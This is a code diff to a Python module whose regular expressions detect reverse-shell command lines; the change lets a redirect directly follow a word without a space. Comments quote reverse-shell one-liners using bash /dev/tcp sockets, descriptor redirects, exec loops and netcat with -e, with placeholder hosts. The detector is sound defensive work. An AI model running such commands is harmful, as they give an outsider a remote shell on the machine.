@@ -83,6 +83,9 @@ _SHELL_NAME: Final = r"(?:ba|da|a|k|z|c|tc)?sh"
 _SHELL: Final = _NAME_START + _SHELL_NAME + _WORD_END
 # at most three options of a command, each a dash and letters (`-i`, `-li`)
 _OPTIONS: Final = r"(?:[ \t]++-[A-Za-z]++){0,3}"
+# the blanks between a word and a redirect, or none: `-i>&` is an option and a redirect, and so is
+# `<&3>&3` two redirects, because a redirect operator ends the word before it
+_BLANKS: Final = r"[ \t]*+"
 # a socket device of bash, which a redirect turns into a connection
 _SOCKET_DEVICE: Final = r"/dev/(?:tcp|udp)/"
 # a redirect operator with a file descriptor before it: `>&`, `&>`, `<>`, `0<`, `5<>`
@@ -112,10 +115,10 @@ _CONNECTOR: Final = _NAME_START + r"(?:nc|ncat|netcat|telnet|openssl[ \t]++s_cli
 # and a command line is one line: a gap between two words never crosses a line break
 REVERSE_SHELL: Final = (
     # 0: a shell whose streams are a socket device: `bash -i >& /dev/tcp/H/P 0>&1`
-    _SHELL + _OPTIONS + r"[ \t]++" + _REDIRECT + r"[ \t]*+" + _SOCKET_DEVICE,
+    _SHELL + _OPTIONS + _BLANKS + _REDIRECT + _BLANKS + _SOCKET_DEVICE,
     # 1: a shell whose input and output are the same descriptor, which is not a standard stream:
     # `sh -i <&3 >&3 2>&3`
-    _SHELL + _OPTIONS + r"[ \t]++" + _FROM_DESCRIPTOR + r"[ \t]++" + _TO_DESCRIPTOR,
+    _SHELL + _OPTIONS + _BLANKS + _FROM_DESCRIPTOR + _BLANKS + _TO_DESCRIPTOR,
     # 2: a descriptor opened on a socket device with exec, then a shell on it or a loop that runs
     # what it reads: `exec 5<>/dev/tcp/H/P; ... do $line 2>&5 >&5; done`
     (
@@ -125,7 +128,10 @@ REVERSE_SHELL: Final = (
         + r"[^\n]{0,120}?(?:"
         + _SHELL
         + _OPTIONS
-        + r"[ \t]++[0-9]?<&[0-9]|\bdo[ \t]++\$\{?\w++\}?[ \t]++[0-9]?>&[0-9])"
+        + _BLANKS
+        + r"[0-9]?<&[0-9]|\bdo[ \t]++\$\{?\w++\}?"
+        + _BLANKS
+        + r"[0-9]?>&[0-9])"
     ),
     # 3: nc, ncat or netcat told to run a program: `-e` or `-c` and a shell, `--exec`, `--sh-exec`;
     # the flag letters are case-exact (`-C` is another option) and a pipe, `;` or `&` ends the
